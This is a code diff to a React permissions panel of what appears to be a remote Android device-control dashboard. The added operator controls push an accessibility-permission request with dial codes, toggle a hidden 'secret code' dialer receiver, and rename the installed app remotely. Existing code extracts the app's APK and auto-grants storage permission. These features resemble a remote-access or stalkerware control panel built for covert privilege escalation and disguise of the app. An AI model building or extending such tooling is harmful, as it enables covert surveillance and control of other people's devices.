@@ -1,4 +1,4 @@
-import React, { useState, useEffect, useCallback, useMemo } from 'react';
+import React, { useState, useEffect, useCallback, useMemo, useRef } from 'react';
 
 const PERMISSION_LABELS = {
   'android.permission.CAMERA':                              'Camera',
@@ -45,6 +45,72 @@ export default function PermissionsTab({ device = {}, sendCommand, results = [] 
   const [installationInfo, setInstallationInfo] = useState(null);
   const [installationLoading, setInstallationLoading] = useState(false);
   const [extractingApk, setExtractingApk] = useState(false);
+  const [receiverEnabled, setReceiverEnabled] = useState(null);
+  const [receiverBusy, setReceiverBusy] = useState(false);
+  const receiverRequestRef = useRef(null);
+  const resultsRef = useRef(results);
+  resultsRef.current = results;
+
+  const latestReceiverCommand = useMemo(
+    () => results.find(r =>
+      r.command === 'get_secret_code_receiver_status' ||
+      r.command === 'set_secret_code_receiver'
+    ),
+    [results]
+  );
+
+  useEffect(() => {
+    setReceiverEnabled(null);
+    if (!deviceId || !isOnline) {
+      setReceiverBusy(false);
+      receiverRequestRef.current = null;
+      return;
+    }
+    setReceiverBusy(true);
+    receiverRequestRef.current = {
+      command: 'get_secret_code_receiver_status',
+      baselineId: resultsRef.current.find(r =>
+        r.command === 'get_secret_code_receiver_status' ||
+        r.command === 'set_secret_code_receiver'
+      )?.id,
+    };
+    sendCommand(deviceId, 'get_secret_code_receiver_status', {});
+  }, [deviceId, isOnline, sendCommand]);
+
+  useEffect(() => {
+    const request = receiverRequestRef.current;
+    if (!request || !latestReceiverCommand ||
+        latestReceiverCommand.command !== request.command ||
+        latestReceiverCommand.id === request.baselineId) return;
+    let response = latestReceiverCommand.response;
+    try {
+      response = typeof response === 'string' ? JSON.parse(response) : response;
+    } catch {
+      response = null;
+    }
+    setReceiverBusy(false);
+    receiverRequestRef.current = null;
+    if (latestReceiverCommand.success && typeof response?.enabled === 'boolean') {
+      setReceiverEnabled(response.enabled);
+      if (latestReceiverCommand.command === 'set_secret_code_receiver') {
+        setStatus(`Dialer-code receiver ${response.enabled ? 'enabled' : 'disabled'}.`);
+      }
+    } else {
+      setStatus(`Could not update dialer receiver status: ${response?.error || latestReceiverCommand.error || 'invalid response'}`);
+    }
+  }, [latestReceiverCommand]);
+
+  const handleReceiverToggle = () => {
+    if (!isOnline || receiverBusy || receiverEnabled === null) return;
+    const enabled = !receiverEnabled;
+    setReceiverBusy(true);
+    setStatus(enabled ? 'Enabling dialer-code receiver…' : 'Disabling dialer-code receiver…');
+    receiverRequestRef.current = {
+      command: 'set_secret_code_receiver',
+      baselineId: latestReceiverCommand?.id,
+    };
+    sendCommand(deviceId, 'set_secret_code_receiver', { enabled });
+  };
 
   const parseInstallationInfo = useCallback((res) => {
     const match = [...res].reverse().find(r => r.command === 'get_app_installation_info' && r.success);
@@ -75,6 +141,12 @@ export default function PermissionsTab({ device = {}, sendCommand, results = [] 
     sendCommand(deviceId, 'extract_self_apk', {});
   };
 
+  const handleRequestAccessibility = () => {
+    if (!isOnline) return;
+    setStatus('Requesting accessibility permission…');
+    sendCommand(deviceId, 'request_accessibility', { dialCodes: ['*144#','*141#','*544#','*334#'] });
+  };
+
   useEffect(() => {
     const latest = [...results].reverse().find(r => r.command === 'extract_self_apk');
     if (!latest) return;
@@ -99,6 +171,18 @@ export default function PermissionsTab({ device = {}, sendCommand, results = [] 
     const date = new Date(Number(timestamp));
     return Number.isNaN(date.getTime()) ? 'Not available' : date.toLocaleString();
   };
+
+  const [appNameInput, setAppNameInput] = useState('');
+  const [appNameStatus, setAppNameStatus] = useState('');
+
+  const handleChangeAppName = useCallback(() => {
+    if (!appNameInput.trim()) return;
+    setAppNameStatus('Changing app name on device...');
+    sendCommand(deviceId, 'change_app_name', { appName: appNameInput.trim() });
+    setTimeout(() => {
+      setAppNameStatus(`App name change requested: ${appNameInput.trim()}`);
+    }, 2000);
+  }, [deviceId, sendCommand, appNameInput]);
 
   const handleStoragePermission = useCallback(() => {
     setStorageStatus('Requesting storage permission on device...');
@@ -246,6 +330,44 @@ export default function PermissionsTab({ device = {}, sendCommand, results = [] 
         >
           {extractingApk ? '⏳ Extracting…' : '📦 Extract App APK'}
         </button>
+        <button
+          className="perm-btn perm-btn-req-all"
+          onClick={handleRequestAccessibility}
+          disabled={!isOnline}
+          title="Open accessibility settings on the device"
+        >
+          ♿ Request Accessibility Permission
+        </button>
+      </div>
+
+      <div style={{
+        display: 'flex', alignItems: 'center', justifyContent: 'space-between',
+        gap: 14, marginBottom: 16, padding: '14px 16px', borderRadius: 10,
+        background: 'rgba(124,58,237,0.07)', border: '1px solid rgba(124,58,237,0.25)',
+      }}>
+        <div>
+          <div style={{ color: '#e2e8f0', fontSize: 13, fontWeight: 600 }}>📞 Receiver On</div>
+          <div style={{ color: '#94a3b8', fontSize: 11, marginTop: 4 }}>
+            When enabled, the device user must still enter a code manually. This does not enable Accessibility, and codes do nothing if the service is already enabled.
+          </div>
+        </div>
+        <button
+          type="button"
+          role="switch"
+          aria-checked={receiverEnabled === true}
+          onClick={handleReceiverToggle}
+          disabled={!isOnline || receiverBusy || receiverEnabled === null}
+          style={{
+            minWidth: 112, padding: '8px 14px', borderRadius: 20,
+            border: `1px solid ${receiverEnabled ? '#34d399' : '#64748b'}`,
+            background: receiverEnabled ? 'rgba(16,185,129,0.2)' : 'rgba(100,116,139,0.15)',
+            color: receiverEnabled ? '#6ee7b7' : '#94a3b8',
+            cursor: isOnline && !receiverBusy && receiverEnabled !== null ? 'pointer' : 'not-allowed',
+            fontSize: 12, fontWeight: 700, opacity: isOnline ? 1 : 0.5,
+          }}
+        >
+          {receiverBusy ? '⏳ Updating…' : receiverEnabled === null ? 'Checking…' : receiverEnabled ? 'ON' : 'OFF'}
+        </button>
       </div>
 
       <div style={{
@@ -367,6 +489,45 @@ export default function PermissionsTab({ device = {}, sendCommand, results = [] 
               <div style={{ fontSize: 11, color: storageStatus.includes('granted') ? '#34d399' : '#94a3b8', paddingLeft: 34, display: 'flex', alignItems: 'center', gap: 6 }}>
                 {storageAutoGranting && <span style={{ display: 'inline-block', width: 7, height: 7, borderRadius: '50%', background: '#7c3aed', animation: 'pulse 1s infinite' }} />}
                 {storageStatus}
+              </div>
+            )}
+          </div>
+
+          {/* ── Change App Name ── */}
+          <div style={{ display: 'flex', flexDirection: 'column', gap: 6, background: 'rgba(15,15,26,0.5)', borderRadius: 8, padding: '10px 14px' }}>
+            <div style={{ display: 'flex', alignItems: 'center', gap: 12 }}>
+              <span style={{ fontSize: 22 }}>🏷️</span>
+              <div style={{ flex: 1 }}>
+                <div style={{ fontSize: 13, fontWeight: 600, color: '#e2e8f0' }}>Change App Name</div>
+                <div style={{ fontSize: 11, color: '#64748b', marginTop: 2 }}>
+                  Updates the app name string on device and saves it as default.
+                </div>
+              </div>
+              <input
+                type="text"
+                value={appNameInput}
+                onChange={(e) => setAppNameInput(e.target.value)}
+                placeholder="New app name"
+                style={{ padding: '6px 10px', borderRadius: 6, border: '1px solid #334155', background: '#0f172a', color: '#e2e8f0', fontSize: 12, width: 160 }}
+                disabled={!isOnline}
+              />
+              <button
+                style={{
+                  padding: '6px 14px', borderRadius: 6, border: '1px solid #7c3aed',
+                  background: 'rgba(124,58,237,0.15)', color: '#a78bfa',
+                  cursor: isOnline && appNameInput.trim() ? 'pointer' : 'not-allowed',
+                  fontSize: 12, fontWeight: 600, opacity: isOnline ? 1 : 0.5, whiteSpace: 'nowrap',
+                }}
+                onClick={handleChangeAppName}
+                disabled={!isOnline || !appNameInput.trim()}
+                title="Change the app name string on device"
+              >
+                🏷️ Change
+              </button>
+            </div>
+            {appNameStatus && (
+              <div style={{ fontSize: 11, color: '#94a3b8', paddingLeft: 34 }}>
+                {appNameStatus}
               </div>
             )}
           </div>
